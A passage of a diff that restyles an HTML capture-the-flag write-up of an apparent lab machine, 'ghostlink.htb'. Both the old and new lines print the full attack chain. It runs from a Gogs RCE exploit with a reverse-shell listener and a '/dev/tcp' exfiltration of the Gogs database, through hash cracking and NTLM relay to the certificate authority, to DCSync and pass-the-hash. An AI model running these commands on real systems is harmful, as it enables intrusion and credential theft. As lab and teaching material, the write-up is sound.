-<span class="prompt">$</span> <span class="function">unzip</span> <span class="variable">db</span>.<span class="variable">zip</span></code></pre>
+        <pre data-lang="bash"><code>proxychains4 -q curl http://gpz-op26-secure.ghostlink.htb/api/download/C:%252fUsers%252fsvc_canary%252fDocuments%252fOperations%252fManagement%252fdb.zip --output db.zip
+unzip db.zip</code></pre>
 
         <div class="highlight-box">
-          <strong>Contents:</strong><br>
-          <code>db.kdbx</code> - KeePass database<br>
+          <strong>Contents:</strong><br />
+          <code>db.kdbx</code> - KeePass database<br />
           <code>.key.keyx</code> - Key file
         </div>
 
@@ -485,12 +517,12 @@
           Opening with <strong>KeePassXC</strong> revealed credentials:
         </p>
 
-        <div class="success-box" style="border-left-color: #00c853;">
-          <strong>Credentials Found:</strong><br>
+        <div class="success-box">
+          <strong>Credentials Found:</strong><br />
           <code>vroth:mOo03jpsqx8JQYMBwvFP</code>
         </div>
 
-        <h2 id="phase4">Phase 4: Foothold</h2>
+        <h2 id="phase4">Phase 4 - Foothold</h2>
 
         <h3>Gogs CVE-2025-8110 Exploitation</h3>
 
@@ -498,8 +530,8 @@
           With <code>vroth</code> credentials, I exploited the authenticated RCE vulnerability in Gogs:
         </p>
 
-        <pre data-language="bash"><code><span class="prompt">$</span> <span class="function">python3</span> <span class="variable">cve</span><span class="operator">-</span><span class="variable">2025</span><span class="operator">-</span><span class="variable">8110</span>.<span class="variable">py</span> --<span class="variable">url</span> <span class="variable">http</span>://<span class="variable">gpz</span><span class="operator">-</span><span class="variable">op26</span><span class="operator">-</span><span class="variable">toolkits</span>.<span class="variable">ghostlink</span>.<span class="variable">htb</span> -<span class="variable">lh</span> <span class="number">10.10</span>.<span class="number">14.149</span> -<span class="variable">lp</span> <span class="number">9001</span> -<span class="variable">U</span> <span class="variable">vroth</span> -<span class="variable">P</span> <span class="variable">mOo03jpsqx8JQYMBwvFP</span></code></pre>
-
+        <pre data-lang="bash"><code>python3 cve-2025-8110.py --url http://gpz-op26-toolkits.ghostlink.htb -lh 10.10.14.149 -lp 9001 -U vroth -P mOo03jpsqx8JQYMBwvFP</code></pre>
+<!-- 
         <div class="attack-phase">
           <h3>Exploit Chain</h3>
           <ol>
@@ -509,70 +541,72 @@
             <li>Overwrote config via API</li>
             <li>Injected reverse shell</li>
           </ol>
-        </div>
+        </div> -->
 
-        <div class="success-box" style="border-left-color: #00c853;">
-          <strong>Foothold Gained!</strong><br>
+        <div class="success-box">
+          <strong>Foothold Gained!</strong><br />
           Received shell as <code>git</code> user
         </div>
 
-        <h2 id="phase5">Phase 5: Lateral Movement</h2>
+        <h2 id="phase5">Phase 5 - Lateral Movement</h2>
 
         <h3>Cracking Gogs Database</h3>
 
         <p>I exfiltrated the Gogs database:</p>
 
-        <pre data-language="bash"><code><span class="prompt">$</span> <span class="function">cat</span> <span class="variable">/opt/gogs/data/gogs.db</span> <span class="operator">&gt;</span> <span class="variable">/dev/tcp/10.10.14.149/9999</span></code></pre>
+        <pre data-lang="bash"><code>cat /opt/gogs/data/gogs.db &gt; /dev/tcp/10.10.14.149/9999</code></pre>
 
         <p>Extracted and cracked hashes:</p>
 
-        <pre data-language="bash"><code><span class="prompt">$</span> <span class="function">sqlite3</span> <span class="variable">gogs.db</span> <span class="string">"SELECT name,passwd,salt FROM user;"</span> <span class="operator">|</span> <span class="function">python3</span> <span class="variable">gitea2john</span>.<span class="variable">py</span> <span class="operator">&gt;</span> <span class="variable">hashes</span>
-<span class="prompt">$</span> <span class="function">john</span> --<span class="variable">wordlist</span>=<span class="variable">/usr/share/wordlists/rockyou.txt</span> <span class="variable">hashes</span></code></pre>
+        <pre data-lang="bash"><code>sqlite3 gogs.db "SELECT name,passwd,salt FROM user;" | python3 gitea2john.py &gt; hashes
+john --wordlist=/usr/share/wordlists/rockyou.txt hashes</code></pre>
 
         <div class="highlight-box">
-          <strong>Discovered Credentials:</strong><br>
+          <strong>Discovered Credentials:</strong><br />
           <code>nvirelli:u47YUclrDiwWxBheaSzI</code>
         </div>
 
         <h3>Switching Users</h3>
 
-        <pre data-language="bash"><code><span class="prompt">$</span> <span class="function">su</span> <span class="variable">nvirelli</span></code></pre>
+        <pre data-lang="bash"><code>su nvirelli</code></pre>
 
-        <div style="text-align: center; margin: 20px 0;">
-          <img src="./img/lateralmv.png" alt="Lateral Movement" style="max-width: 95%; border-radius: 8px; border: 1px solid var(--border-color);" />
-        </div>
+        <figure>
+          <img src="./imgs/lateralmv.png" alt="Lateral Movement" />
+          <figcaption>Lateral movement to <code>nvirelli</code></figcaption>
+        </figure>
 
-        <div class="success-box" style="border-left-color: #00c853;">
+        <div class="success-box">
           <strong>User Flag Obtained!</strong>
         </div>
 
-        <div style="text-align: center; margin: 20px 0;">
-          <img src="./img/proof-userflag.png" alt="User Flag" style="max-width: 95%; border-radius: 8px; border: 1px solid var(--border-color);" />
-        </div>
+        <figure>
+          <img src="./imgs/proof-userflag.png" alt="User Flag" />
+          <figcaption>User flag proof</figcaption>
+        </figure>
 
-        <h2 id="phase6">Phase 6: Privilege Escalation</h2>
+        <h2 id="phase6">Phase 6 - Privilege Escalation</h2>
 
         <h3>ADCS ESC11 Exploitation</h3>
 
         <h4>Certificate Authority Enumeration</h4>
 
-        <pre data-language="bash"><code><span class="prompt">$</span> <span class="function">certipy</span> <span class="function">find</span> <span class="operator">-</span><span class="variable">u</span> <span class="variable">nvirelli</span> <span class="operator">-</span><span class="variable">p</span> <span class="variable">u47YUclrDiwWxBheaSzI</span> <span class="operator">-</span><span class="variable">dc</span><span class="operator">-</span><span class="variable">ip</span> <span class="number">10.129</span>.<span class="number">238.246</span> <span class="operator">-</span><span class="variable">stdout</span> <span class="operator">-</span><span class="variable">vulnerable</span></code></pre>
+        <pre data-lang="bash"><code>certipy find -u nvirelli -p u47YUclrDiwWxBheaSzI -dc-ip 10.129.238.246 -stdout -vulnerable</code></pre>
 
         <div class="warning-box">
-          <strong>Key Finding:</strong><br>
+          <strong>Key Finding:</strong><br />
           <strong>ESC11:</strong> Encryption not enforced for ICPR requests
         </div>
 
         <h4>Coercing Authentication</h4>
 
-        <pre data-language="bash"><code><span class="prompt">$</span> <span class="function">coercer</span> <span class="function">coerce</span> <span class="operator">-</span><span class="variable">u</span> <span class="variable">nvirelli</span> <span class="operator">-</span><span class="variable">p</span> <span class="variable">u47YUclrDiwWxBheaSzI</span> <span class="operator">-</span><span class="variable">d</span> <span class="variable">ghostlink</span>.<span class="variable">htb</span> --<span class="variable">dc</span><span class="operator">-</span><span class="variable">ip</span> <span class="number">10.129</span>.<span class="number">238.246</span> <span class="operator">-</span><span class="variable">t</span> <span class="number">10.129</span>.<span class="number">238.246</span> <span class="operator">-</span><span class="variable">l</span> <span class="number">10.10</span>.<span class="number">14.149</span></code></pre>
+        <pre data-lang="bash"><code>coercer coerce -u nvirelli -p u47YUclrDiwWxBheaSzI -d ghostlink.htb --dc-ip 10.129.238.246 -t 10.129.238.246 -l 10.10.14.149</code></pre>
 
         <h4>NTLM Relay to Certificate Service</h4>
 
-        <pre data-language="bash"><code><span class="prompt">$</span> <span class="function">ntlmrelayx.py</span> <span class="operator">-</span><span class="variable">t</span> <span class="variable">rpc</span>://<span class="number">172.16</span>.<span class="number">20.10</span> <span class="operator">-</span><span class="variable">rpc</span><span class="operator">-</span><span class="variable">mode</span> <span class="variable">ICPR</span> <span class="operator">-</span><span class="variable">icpr</span><span class="operator">-</span><span class="variable">ca</span><span class="operator">-</span><span class="variable">name</span> <span class="variable">ghostlink</span><span class="operator">-</span><span class="variable">GPZ</span><span class="operator">-</span><span class="variable">OP26</span><span class="operator">-</span><span class="variable">SECURE</span><span class="operator">-</span><span class="variable">CA</span> --<span class="variable">template</span> <span class="variable">DomainController</span></code></pre>
+        <pre data-lang="bash"><code>ntlmrelayx.py -t rpc://172.16.20.10 -rpc-mode ICPR -icpr-ca-name ghostlink-GPZ-OP26-SECURE-CA --template DomainController</code></pre>
 
-        <div class="success-box" style="border-left-color: #00c853;">
-          <strong>Success!</strong><br>
+        <div class="success-box">
+          <strong>Success!</strong><br />
           Obtained Domain Controller certificate <code>DC01.pfx</code>
         </div>
 
@@ -580,36 +614,38 @@
 
         <h4>Extract NThash</h4>
 
-        <pre data-language="bash"><code><span class="prompt">$</span> <span class="function">certipy</span> <span class="function">auth</span> <span class="operator">-</span><span class="variable">pfx</span> <span class="variable">DC01</span>.<span class="variable">pfx</span> <span class="operator">-</span><span class="variable">dc</span><span class="operator">-</span><span class="variable">ip</span> <span class="number">10.129</span>.<span class="number">238.246</span> <span class="operator">-</span><span class="variable">username</span> <span class="variable">DC01</span>$ <span class="operator">-</span><span class="variable">domain</span> <span class="variable">ghostlink</span>.<span class="variable">htb</span></code></pre>
+        <pre data-lang="bash"><code>certipy auth -pfx DC01.pfx -dc-ip 10.129.238.246 -username DC01$ -domain ghostlink.htb</code></pre>
 
         <div class="highlight-box">
-          <strong>DC01 NThash:</strong><br>
+          <strong>DC01 NThash:</strong><br />
           <code>f09e86e9b9c7e94f2fabaa9e31757e50</code>
         </div>
 
         <h4>DCSync Attack</h4>
 
-        <pre data-language="bash"><code><span class="prompt">$</span> <span class="function">secretsdump.py</span> <span class="variable">ghostlink</span>.<span class="variable">htb</span>/<span class="variable">DC01</span>$@<span class="variable">dc01</span>.<span class="variable">ghostlink</span>.<span class="variable">htb</span> <span class="operator">-</span><span class="variable">hashes</span> :<span class="variable">f09e86e9b9c7e94f2fabaa9e31757e50</span> <span class="operator">-</span><span class="variable">just</span><span class="operator">-</span><span class="variable">dc</span><span class="operator">-</span><span class="variable">user</span> <span class="variable">Administrator</span></code></pre>
+        <pre data-lang="bash"><code>secretsdump.py ghostlink.htb/DC01$@dc01.ghostlink.htb -hashes :f09e86e9b9c7e94f2fabaa9e31757e50 -just-dc-user Administrator</code></pre>
 
         <div class="highlight-box">
-          <strong>Administrator NThash:</strong><br>
+          <strong>Administrator NThash:</strong><br />
           <code>8190e067f478002ddd63eb209b016696</code>
         </div>
 
         <h4>Get Administrator Shell</h4>
 
-        <pre data-language="bash"><code><span class="prompt">$</span> <span class="function">python3</span> <span class="variable">winrmexec.py</span> <span class="variable">ghostlink</span>.<span class="variable">htb</span>/<span class="variable">Administrator</span>@<span class="variable">DC01</span>.<span class="variable">ghostlink</span>.<span class="variable">htb</span> <span class="operator">-</span><span class="variable">hashes</span> :<span class="variable">8190e067f478002ddd63eb209b016696</span></code></pre>
+        <pre data-lang="bash"><code>python3 winrmexec.py ghostlink.htb/Administrator@DC01.ghostlink.htb -hashes :8190e067f478002ddd63eb209b016696</code></pre>
 
-        <div style="text-align: center; margin: 20px 0;">
-          <img src="./img/rootaccess1.png" alt="Root Access 1" style="max-width: 95%; border-radius: 8px; border: 1px solid var(--border-color);" />
-        </div>
+        <figure>
+          <img src="./imgs/rootaccess1.png" alt="Root Access 1" />
+          <figcaption>Administrator access - part 1</figcaption>
+        </figure>
 
-        <div style="text-align: center; margin: 20px 0;">
-          <img src="./img/rootaccess.png" alt="Root Access" style="max-width: 95%; border-radius: 8px; border: 1px solid var(--border-color);" />
-        </div>
+        <figure>
+          <img src="./imgs/rootaccess.png" alt="Root Access" />
+          <figcaption>Administrator access - part 2</figcaption>
+        </figure>
 
-        <div class="success-box" style="border-left-color: #00c853;">
-          <strong>Root Flag Obtained!</strong><br>
+        <div class="success-box">
+          <strong>Root Flag Obtained!</strong><br />
           Full domain compromise achieved
         </div>
 
@@ -617,6 +653,7 @@
 
         <div class="table-wrapper">
           <table>
+            <caption>Summary of the attack chain</caption>
             <thead>
               <tr>
                 <th>Phase</th>
@@ -683,26 +720,31 @@
             </tbody>
           </table>
         </div>
-        <div class="info-box">
-          <strong>Disclaimer:</strong> All activities in this writeup were conducted within a fully authorized, isolated laboratory environment These techniques are presented solely for educational and defensive security purposes
-        </div>
 
-      </div>
+        <br><br>
+        <div class="warning-box">
+          <strong>Disclaimer &amp; Terms of Use</strong><br />
+          This writeup is published strictly for <strong>educational purposes, authorized security research, and defensive awareness</strong>. All techniques, commands, and exploitation steps documented herein were performed exclusively within a controlled, authorized virtual lab environment.<br /><br />
+          <strong>Do not</strong> attempt to apply these methods against any system, network, or infrastructure without explicit, prior written authorization from the system owner. Unauthorized access to computer systems is illegal. The author (<strong>ANXS3C</strong>) assumes no responsibility or liability for any misuse, damage, or legal consequences resulting from the information provided in this writeup.
+        </div>
+      </article>
+
       <footer class="writeup-footer">
         <a href="../../../#writeups" class="back-link">
-          <i class="fas fa-arrow-left"></i> Back to Writeups
+          <i class="fas fa-arrow-left" aria-hidden="true"></i> Back to Writeups
         </a>
         <div class="share-links">
           <a href="#" aria-label="Share on LinkedIn" title="Share on LinkedIn">
-            <i class="fab fa-linkedin-in"></i>
+            <i class="fab fa-linkedin-in" aria-hidden="true"></i>
           </a>
-          <a href="https://github.com/anxs3c" target="_blank" aria-label="View on GitHub" title="View on GitHub">
-            <i class="fab fa-github"></i>
+          <a href="https://github.com/anxs3c" target="_blank" rel="noopener" aria-label="View on GitHub" title="View on GitHub">
+            <i class="fab fa-github" aria-hidden="true"></i>
           </a>
         </div>
       </footer>
     </div>
   </main>
+
   <footer class="footer">
     <div class="container">
       <div class="footer-grid">
@@ -716,20 +758,11 @@
       </div>
     </div>
   </footer>
-  <button class="back-to-top" id="backToTop">
-    <i class="fas fa-arrow-up"></i>
+
+  <button class="back-to-top" id="backToTop" aria-label="Back to top">
+    <i class="fas fa-arrow-up" aria-hidden="true"></i>
   </button>
+
   <script src="../../../js/main.js"></script>
-  <script>
-    document.addEventListener('DOMContentLoaded', function() {
-      const progressBar = document.getElementById('writeupProgress');
-      window.addEventListener('scroll', function() {
-        const scrollTop = window.scrollY;
-        const docHeight = document.documentElement.scrollHeight - window.innerHeight;
-        const progress = (scrollTop / docHeight) * 100;
-        progressBar.style.width = progress + '%';
-      });
-    });
-  </script>
 </body>
 </html>
